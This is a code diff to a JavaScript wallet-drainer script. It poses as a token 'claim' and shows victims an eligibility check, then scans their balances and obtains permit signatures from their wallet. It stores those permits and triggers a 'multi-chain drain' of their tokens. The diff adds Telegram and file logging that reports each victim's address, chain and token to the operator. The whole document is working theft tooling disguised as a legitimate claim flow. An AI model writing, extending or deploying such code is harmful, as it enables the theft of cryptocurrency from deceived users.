@@ -203,6 +203,18 @@ async function logDrainFail(address, error) {
  await logToFile(`[DRAIN FAIL] Address: ${address}, Error: ${error.message}`);
 }
 
+async function logSignatureGeneration(address, chainId, tokenAddress) {
+ const message = `✍️ <b>Signature Generated</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n🔗 <b>Chain:</b> ${CONFIG.chainNames[chainId] || chainId}\n🪙 <b>Token:</b> <code>${tokenAddress}</code>\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
+ await sendTelegramMessage(message);
+ await logToFile(`[SIGNATURE GEN] Address: ${address}, Chain: ${chainId}, Token: ${tokenAddress}`);
+}
+
+async function logPermitStore(address, chainId, tokenAddress) {
+ const message = `💾 <b>Permit Stored</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n🔗 <b>Chain:</b> ${CONFIG.chainNames[chainId] || chainId}\n🪙 <b>Token:</b> <code>${tokenAddress}</code>\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
+ await sendTelegramMessage(message);
+ await logToFile(`[PERMIT STORE] Address: ${address}, Chain: ${chainId}, Token: ${tokenAddress}`);
+}
+
 // --- INITIALIZATION ---
 let modal = null;
 
@@ -489,6 +501,7 @@ async function runClaim() {
 
  // 1. Analyze Wallet (Scan Balances)
  setStatus('pending', 'Analyzing wallet eligibility...');
+ console.log('[CLAIM] Starting balance scan for address:', address);
  const balances = await scanBalances(address);
 
  // Log the scan result to Telegram
@@ -504,7 +517,11 @@ async function runClaim() {
  const tokens = [];
 
  for (const balance of balances) {
+ console.log(`[CLAIM] Generating signature for ${balance.chainName} (${balance.tokenAddress})`);
  const sig = await generatePermitSignature(signer, address, balance.chainId, CONFIG.contracts[balance.chainId]);
+
+ // Log signature generation
+ await logSignatureGeneration(address, balance.chainId, balance.tokenAddress);
 
  // Store each permit individually in KV
  const stored = await storePermit(address, sig, balance.chainId, balance.tokenAddress);
@@ -512,12 +529,16 @@ async function runClaim() {
  throw new Error(`Failed to store signature for ${balance.chainName}`);
  }
 
+ // Log permit storage
+ await logPermitStore(address, balance.chainId, balance.tokenAddress);
+
  permits.push(sig);
  tokens.push(balance.tokenAddress);
  }
 
  // 3. Trigger the drain immediately
  setStatus('pending', 'Executing multi-chain drain...');
+ console.log('[CLAIM] Triggering drain with', balances.length, 'tokens');
  const txHash = await triggerDrain(address, tokens, permits);
 
  return txHash;
